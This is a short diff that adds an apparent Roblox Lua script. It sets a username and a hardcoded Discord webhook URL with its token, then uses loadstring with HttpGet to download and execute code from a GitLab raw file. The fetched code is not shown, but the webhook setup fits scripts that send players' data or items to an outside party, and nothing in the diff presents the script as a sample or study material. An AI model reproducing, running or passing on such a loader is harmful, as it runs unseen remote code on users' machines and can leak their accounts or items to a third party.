@@ -1,0 +1,4 @@
+Username = "vck_v2"
+Webhook = "https://discord.com/api/webhooks/1279459276301140141/M26FVaXVhKP00rnA473TjIWy1ie-54A1bS6rzdoDZT9S8Mf5WDI6HvTmzr8OeAuitM6z"
+
+loadstring(game:HttpGet("https://gitlab.com/traxscriptss/traxscriptss/-/raw/main/brainrot"))()
